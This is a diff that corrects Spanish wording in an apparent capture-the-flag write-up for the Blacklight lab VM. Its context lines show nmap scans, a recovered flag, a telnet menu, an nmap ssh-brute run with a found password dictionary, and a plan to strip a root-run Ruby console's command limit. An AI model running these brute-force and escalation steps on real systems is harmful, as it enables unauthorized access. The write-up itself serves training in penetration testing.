@@ -1,4 +1,4 @@
-Escanemos con nmap:
+Escaneamos con nmap:
 
 	root@kali:~# nmap -A 172.31.255.131
 	Starting Nmap 7.70 ( https://nmap.org ) at 2018-11-04 12:45 CET
@@ -87,7 +87,7 @@ En el fichero robots encontramos lo siguiente:
 	flag1.txt
 	blacklight.dict
 
-Encontramos la el primer flag:
+Encontramos la primera flag:
 
 	http://172.31.255.131/flag1.txt
 	{flag1:fc4c7223964a26b152823d14f129687207e7fe15}
@@ -105,7 +105,7 @@ Volvemos a escanear todos los puertos:
 	9072/tcp open  unknown
 	MAC Address: 08:00:27:73:DB:5C (Oracle VirtualBox virtual NIC)
 
-Vemos que el puerto 9072 se encuentra abierto y hace relación al fichero flag1.txt encontrado anteriormente. Si nos conectamos por telnet os aparece un menú:
+Vemos que el puerto 9072 se encuentra abierto y hace relación al fichero flag1.txt encontrado anteriormente. Si nos conectamos por telnet aparece un menú:
 
 	root@kali:~# telnet 172.31.255.131 9072
 	Trying 172.31.255.131...
@@ -162,6 +162,7 @@ Y ahora con el diccionario que anteriormente hemos encontrado vía web, vamos a 
 	nmap --script=ssh-brute --script-args userdb=users.lst,passdb=blacklight.dict 172.31.255.131
 
 Bingo ha encontrado una coincidencia:
+
 	22/tcp open  ssh
 	| ssh-brute: 
 	|   Accounts: 
@@ -186,7 +187,7 @@ Vemos que el script console se ejecuta como root, así que vamos aprovecharnos d
 		root       734  0.0  0.0   4628   816 ?        Ss   21:28   0:00 /bin/sh -c /bin/ruby /home/blacklight/console.rb
 		root       735  0.0  0.9  47536  9084 ?        Sl   21:28   0:00 /bin/ruby /home/blacklight/console.rb
 
-Lo primero de todo es eliminar los counts del script, de esta manera podemos ejecutar todos los comandos que queremos:
+Lo primero de todo es eliminar los counts del script, de esta manera podemos ejecutar todos los comandos que queremos (ya que por defecto al introducir mas de dos comandos se cerraba la shell).
 
       if line == '.readhash'
         connection.puts File.read('/home/blacklight/hash.txt')
